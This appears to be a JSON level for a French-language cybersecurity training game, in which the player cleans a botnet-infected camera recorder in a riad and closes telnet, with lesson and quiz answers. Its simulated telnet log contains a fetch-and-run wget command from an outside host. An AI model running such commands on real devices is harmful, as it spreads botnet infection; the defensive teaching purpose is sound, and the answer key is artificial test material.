@@ -1,0 +1,337 @@
+{
+  "id": "009",
+  "title": "Les caméras du riad font des choses bizarres",
+  "reward": 700,
+  "timeLimitMinutes": 0,
+  "signature": "Rachid",
+  "ticket": {
+    "from": "rachid@riad-zitoun.ma (propriétaire)",
+    "priority": "NORMALE",
+    "subject": "Internet très lent et caméras qui chauffent",
+    "body": [
+      "\"Salam, depuis quelques jours l'internet du riad est très lent pour les clients.",
+      " Le boîtier qui enregistre les caméras de surveillance chauffe beaucoup.",
+      " Le technicien l'a installé il y a 2 ans et on n'y a jamais touché. Tu peux regarder ?\""
+    ]
+  },
+  "role": [
+    "TON RÔLE : tu es connecté (root) au boîtier d'enregistrement 'nvr-riad' (un petit Linux).",
+    "TON BUT  : trouver ce qui sature internet, le supprimer et fermer la porte laissée ouverte par défaut."
+  ],
+  "machine": {
+    "hostname": "nvr-riad",
+    "users": [
+      {
+        "name": "root",
+        "password": "Nvr#Root-1407!"
+      },
+      {
+        "name": "admin",
+        "password": "admin"
+      }
+    ],
+    "files": [
+      {
+        "name": "/tmp/.x86",
+        "lines": [
+          "ELF (fichier binaire illisible)",
+          "...attack udp flood ...",
+          "...cnc.botnet.example ..."
+        ]
+      },
+      {
+        "name": "/etc/nvr/cameras.conf",
+        "lines": [
+          "camera1 = cour",
+          "camera2 = entrée",
+          "camera3 = terrasse"
+        ]
+      },
+      {
+        "name": "telnet.log",
+        "lines": [
+          "20/Nov 04:12:01 telnet: login FAILED admin from 222.186.30.112",
+          "20/Nov 04:12:03 telnet: login OK admin from 222.186.30.112 (mot de passe 'admin')",
+          "20/Nov 04:12:09 telnet: admin : wget http://222.186.30.112/x86 -O /tmp/.x86 ; /tmp/.x86",
+          "22/Nov 11:00:00 telnet: login OK admin from 222.186.30.112"
+        ]
+      }
+    ],
+    "processes": [
+      {
+        "pid": 1,
+        "user": "root",
+        "cpu": 0.1,
+        "command": "/sbin/init",
+        "essential": true
+      },
+      {
+        "pid": 318,
+        "user": "root",
+        "cpu": 0.2,
+        "command": "sshd",
+        "essential": true
+      },
+      {
+        "pid": 422,
+        "user": "root",
+        "cpu": 0.0,
+        "command": "cron",
+        "essential": true
+      },
+      {
+        "pid": 512,
+        "user": "root",
+        "cpu": 6.5,
+        "command": "nvr-record (enregistrement des caméras)",
+        "essential": true
+      },
+      {
+        "pid": 1337,
+        "user": "admin",
+        "cpu": 71.0,
+        "command": "/tmp/.x86 (attaque UDP vers 203.0.113.50)",
+        "essential": false,
+        "respawnCron": ".x86",
+        "respawnFile": "/tmp/.x86"
+      }
+    ],
+    "cron": [
+      "0 4 * * *   /usr/bin/nvr-cleanup (efface les vieilles vidéos)",
+      "*/2 * * * * /tmp/.x86"
+    ],
+    "ports": [
+      {
+        "port": 23,
+        "service": "telnet (ancien, non chiffré)",
+        "address": "0.0.0.0"
+      },
+      {
+        "port": 80,
+        "service": "interface web des caméras",
+        "address": "192.168.1.20"
+      },
+      {
+        "port": 554,
+        "service": "rtsp (vidéo des caméras)",
+        "address": "192.168.1.20"
+      }
+    ]
+  },
+  "objectives": [
+    {
+      "id": "bot",
+      "label": "bot arrêté",
+      "type": "processKilled",
+      "process": ".x86"
+    },
+    {
+      "id": "cron",
+      "label": "relance supprimée",
+      "type": "cronRemoved",
+      "contains": ".x86"
+    },
+    {
+      "id": "file",
+      "label": "bot supprimé",
+      "type": "fileDeleted",
+      "file": "/tmp/.x86"
+    },
+    {
+      "id": "telnet",
+      "label": "telnet fermé (port 23)",
+      "type": "portBlocked",
+      "port": 23
+    },
+    {
+      "id": "pwd",
+      "label": "mot de passe 'admin' changé",
+      "type": "passwordChanged",
+      "user": "admin"
+    }
+  ],
+  "warnings": [
+    {
+      "when": "processKilled",
+      "value": "nvr-record",
+      "message": [
+        "ATTENTION : nvr-record enregistre les caméras ! Le riad n'est plus surveillé."
+      ]
+    },
+    {
+      "when": "portBlocked",
+      "value": "554",
+      "message": [
+        "Attention : 554, c'est la vidéo des caméras (réseau local). Rouvre-le :  ufw allow 554"
+      ]
+    },
+    {
+      "when": "portBlocked",
+      "value": "80",
+      "message": [
+        "Attention : 80, c'est l'interface des caméras pour Rachid. Rouvre-le :  ufw allow 80"
+      ]
+    }
+  ],
+  "steps": [
+    {
+      "title": "Trouver le coupable",
+      "instruction": "Regarde ce qui consomme :  top",
+      "doneWhen": {
+        "type": "commandRun",
+        "command": "ps"
+      },
+      "explanation": [
+        "[OK] /tmp/.x86 (utilisateur admin) mange 71 % du processeur et attaque une adresse avec des paquets UDP.",
+        "     Le boîtier fait partie d'un BOTNET : une armée d'appareils piratés qui attaque d'autres sites."
+      ],
+      "hints": [
+        "Un programme utilise presque tout le processeur.",
+        "La commande top les classe.",
+        "Tape exactement :  top"
+      ],
+      "impliedByLater": true
+    },
+    {
+      "title": "Arrêter le bot",
+      "instruction": "Arrête-le :  kill 1337",
+      "doneWhen": {
+        "type": "objective",
+        "objective": "bot"
+      },
+      "explanation": [
+        "[OK] Le bot est arrêté. Internet redevient rapide... jusqu'à la prochaine relance ?"
+      ],
+      "hints": [
+        "Le PID est dans top.",
+        "C'est 1337 (un clin d'œil de pirate).",
+        "Tape exactement :  kill 1337"
+      ],
+      "impliedByLater": true
+    },
+    {
+      "title": "Supprimer la relance",
+      "instruction": "Supprime la tâche pirate :  crontab -d 2",
+      "doneWhen": {
+        "type": "objective",
+        "objective": "cron"
+      },
+      "explanation": [
+        "[OK] Plus de relance toutes les 2 minutes. (La tâche n°1 nettoie les vieilles vidéos : on la garde.)"
+      ],
+      "hints": [
+        "Regarde d'abord avec crontab -l.",
+        "La ligne pirate lance /tmp/.x86 : c'est la n°2.",
+        "Tape exactement :  crontab -d 2"
+      ]
+    },
+    {
+      "title": "Supprimer le bot",
+      "instruction": "Supprime son fichier :  rm /tmp/.x86",
+      "doneWhen": {
+        "type": "objective",
+        "objective": "file"
+      },
+      "explanation": [
+        "[OK] Le bot est supprimé."
+      ],
+      "hints": [
+        "Le fichier est caché dans /tmp.",
+        "Son nom commence par un point.",
+        "Tape exactement :  rm /tmp/.x86"
+      ]
+    },
+    {
+      "title": "Trouver l'entrée",
+      "instruction": "Regarde les ports ouverts :  netstat",
+      "doneWhen": {
+        "type": "commandRun",
+        "command": "netstat"
+      },
+      "explanation": [
+        "[OK] Le port 23 (telnet) est ouvert à TOUT Internet. telnet est un vieux protocole sans chiffrement.",
+        "     Dans telnet.log : connexion avec admin / admin, le mot de passe PAR DÉFAUT du boîtier."
+      ],
+      "hints": [
+        "Le pirate est entré par un service réseau.",
+        "Les ports se voient avec netstat.",
+        "Tape exactement :  netstat"
+      ],
+      "impliedByLater": true
+    },
+    {
+      "title": "Fermer telnet",
+      "instruction": "Ferme le port 23 :  ufw deny 23",
+      "doneWhen": {
+        "type": "objective",
+        "objective": "telnet"
+      },
+      "explanation": [
+        "[OK] telnet n'est plus accessible depuis Internet."
+      ],
+      "hints": [
+        "telnet utilise le port 23.",
+        "ufw peut bloquer un port.",
+        "Tape exactement :  ufw deny 23"
+      ]
+    },
+    {
+      "title": "Changer le mot de passe par défaut",
+      "instruction": "Change le mot de passe 'admin' :  passwd admin",
+      "doneWhen": {
+        "type": "objective",
+        "objective": "pwd"
+      },
+      "explanation": [
+        "[OK] Le mot de passe d'usine n'existe plus. Le riad ne fait plus partie du botnet."
+      ],
+      "hints": [
+        "Le compte utilisé par le pirate est admin.",
+        "Son mot de passe était 'admin' (celui d'usine).",
+        "Tape :  passwd admin"
+      ]
+    }
+  ],
+  "lesson": [
+    "FICHE DE COURS : OBJETS CONNECTÉS ET BOTNETS",
+    "",
+    "1. Caméras, box, imprimantes... sont des petits ordinateurs, souvent jamais mis à jour.",
+    "2. Les botnets (comme Mirai) testent automatiquement les mots de passe D'USINE (admin/admin) sur telnet.",
+    "3. L'appareil piraté attaque d'autres sites (DDoS) : internet lent, appareil qui chauffe.",
+    "4. Réagir : arrêter le bot, supprimer la relance et le fichier.",
+    "5. Prévenir : changer TOUS les mots de passe par défaut, fermer telnet, faire les mises à jour,",
+    "   et ne pas exposer les appareils sur Internet sans raison."
+  ],
+  "quiz": [
+    {
+      "question": "Comment le pirate est-il entré dans le boîtier ?",
+      "choices": [
+        "avec le mot de passe d'usine admin/admin",
+        "par un virus dans une vidéo",
+        "en volant le boîtier"
+      ],
+      "answer": 0,
+      "explanation": "Les botnets essaient automatiquement les mots de passe par défaut."
+    },
+    {
+      "question": "Un botnet, c'est :",
+      "choices": [
+        "une armée d'appareils piratés contrôlés à distance",
+        "un robot de cuisine",
+        "un antivirus"
+      ],
+      "answer": 0,
+      "explanation": "Chaque appareil piraté obéit au serveur de commande (C&C) du pirate."
+    },
+    {
+      "question": "Pourquoi fermer telnet (port 23) ?",
+      "choices": [
+        "vieux protocole non chiffré, très attaqué",
+        "il est trop rapide",
+        "il sert à la vidéo"
+      ],
+      "answer": 0,
+      "explanation": "telnet envoie tout en clair ; on utilise SSH à la place, et seulement si c'est nécessaire."
+    }
+  ]
+}
